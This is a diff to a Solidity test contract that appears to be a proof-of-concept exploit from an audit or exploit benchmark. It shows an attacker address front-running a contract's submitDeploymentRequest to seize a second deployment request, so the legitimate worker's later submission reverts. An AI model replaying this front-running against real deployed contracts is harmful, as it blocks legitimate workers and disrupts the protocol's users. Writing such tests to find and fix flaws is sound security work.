@@ -1,71 +1,59 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_446_L05_r1 is ExhibitHarness {
-    address constant LEGIT_WORKER = address(0xB0B);
-    address constant ATTACKER = address(0xBAD);
-    address constant VICTIM = address(0xCAFE);
-
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+    function _createRequest(address user, bytes32 pid, string memory proposal)
+        private
+        returns (bytes32 rid)
+    {
+        vm.prank(user);
+        rid = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "server");
     }
 
-    function _fundVictim() private {
-        mockToken.mint(VICTIM, 1000e18);
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createRequest(bytes32 pid) private returns (bytes32 requestID) {
-        vm.prank(VICTIM);
-        requestID = blueprint.createAgentWithToken(
-            pid, "base64Proposal", address(0), "serverURL", address(mockToken)
-        );
+    function _submitData(bytes32 pid, bytes32 rid) private pure returns (bytes memory) {
+        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, rid);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
-        _victim(VICTIM);
-        _attacker(ATTACKER);
+
+        address attacker = address(0xA77AC);
+        address worker = address(0xB0B);
+        address user = address(0xCAFE);
+
+        _attacker(attacker);
+        _victim(worker);
         _protocol(address(blueprint));
 
-        _setupPayment();
-        _fundVictim();
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 pid2 = bytes32(uint256(2));
 
-        // Attacker registers as a worker
-        vm.prank(ATTACKER);
-        blueprint.setWorkerPublicKey(hex"1234");
+        bytes32 rid1 = _createRequest(user, pid1, "proposal-one");
+        bytes32 rid2 = _createRequest(user, pid2, "proposal-two");
 
-        // Create two issued deployment requests
-        bytes32 pidA = bytes32(uint256(0xA1));
-        bytes32 pidB = bytes32(uint256(0xB2));
-        bytes32 reqA = _createRequest(pidA);
-        bytes32 reqB = _createRequest(pidB);
-
-        // Before probe: legitimate worker picks up request A
-        vm.prank(LEGIT_WORKER);
+        // Legitimate worker accepts the first issued request.
+        vm.prank(worker);
         bool okBefore = _probe(
-            "workerPickup",
+            "worker_submit_deployment_request",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidA, reqA)
+            _submitData(pid1, rid1)
         );
-        assertTrue(okBefore, "legit worker should pick up request A");
+        assertTrue(okBefore, "legitimate worker submit should succeed before attack");
 
-        // Attack: attacker picks up request B
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pidB, reqB);
+        // Attacker front-runs and picks up the second issued request.
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(pid2, rid2);
 
-        // After probe: legitimate worker tries request B, should revert
-        vm.prank(LEGIT_WORKER);
+        // A fresh legitimate worker operation on the second request must now revert.
+        vm.prank(worker);
         bool okAfter = _probe(
-            "workerPickup",
+            "worker_submit_deployment_request",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidB, reqB)
+            _submitData(pid2, rid2)
         );
-        assertFalse(okAfter, "legit worker should be blocked from request B");
+        assertFalse(okAfter, "legitimate worker submit should be blocked after attacker pickup");
     }
 }
